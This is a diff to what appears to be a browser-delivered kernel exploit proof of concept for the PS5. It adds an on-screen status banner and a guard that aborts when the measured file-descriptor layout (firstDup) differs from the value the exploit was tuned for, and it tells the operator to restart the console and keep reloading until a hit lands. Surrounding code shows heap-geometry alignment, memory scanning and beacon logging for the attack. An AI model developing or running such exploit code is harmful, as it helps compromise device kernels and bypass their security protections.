@@ -121,6 +121,23 @@ function p756Str(s) {
   return p;
 }
 function p756Sync(tag, data) { try { send_beacon_sync(tag, data); } catch (e) {} }
+// Big on-screen banner (runs in the page realm, document is available) to tell the
+// operator when the console booted into a bad heap state that cannot land a hit.
+function p756Banner(msg, color) {
+  try {
+    var el = document.getElementById('p756banner');
+    if (!el) {
+      el = document.createElement('div');
+      el.id = 'p756banner';
+      el.style.cssText = 'position:fixed;top:0;left:0;right:0;z-index:2147483647;' +
+        'font:bold 30px sans-serif;color:#fff;padding:28px 20px;text-align:center;' +
+        'line-height:1.35;box-shadow:0 4px 24px rgba(0,0,0,.6);';
+      document.body.appendChild(el);
+    }
+    el.style.background = color || '#c0392b';
+    el.textContent = msg;
+  } catch (e) {}
+}
 function p756U32(bytes, off) {
   return (bytes[off] | (bytes[off + 1] << 8) | (bytes[off + 2] << 16) | (bytes[off + 3] << 24)) >>> 0;
 }
@@ -1236,8 +1253,17 @@ function poc_done() {
     const wc = rv('writeCmdR2'), rc = rv('readCmdR2'), sub = rv('submitR2'), sl = rv('sleepR2');
     q.firstDup = rv('dupFirst');
     // fat-PS5 / fat-like-boot adaptive: firstDup=17 (3 extra baseline fds) misaligns the fd-table geometry -> hit=-1.
-    // Measure firstDup and shift preEndFd to match the geometry the exploit was tuned for (firstDup=14). ZigZag fat-PS5 fix.
     q.fdAlign = Math.max(-8, Math.min(8, q.firstDup - P756_REFERENCE_FIRST_DUP));
+    // Bad-boot guard: only firstDup=14 reliably lands a hit; firstDup=17 (shifted heap) misses
+    // and can panic in the cleanup write. Stop early (before any kernel write) and tell the
+    // operator to restart. Set window.P756_REQUIRE_DUP14=false to force-run a bad boot anyway.
+    if (q.firstDup !== 14 && (typeof window === 'undefined' || window.P756_REQUIRE_DUP14 !== false)) {
+      p756Banner('BAD BOOT STATE (firstDup=' + q.firstDup + ') - RESTART THE PS5, then reopen the User\u2019s Guide. (need firstDup=14)', '#c0392b');
+      p756Sync('P756WARN', `firstDup=${q.firstDup}|action=restart_console|aborted=1`);
+      q.stop = true;
+    } else if (q.firstDup === 14) {
+      p756Banner('GOOD BOOT (firstDup=14) - running exploit, keep reloading until hit', '#1e8449');
+    }
     let ctl = 0, patN = 0;
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === P756_VPLEN / 8) ? 1 : 0; } catch (e) {}
     const err = p756ReadErrno(v, q);
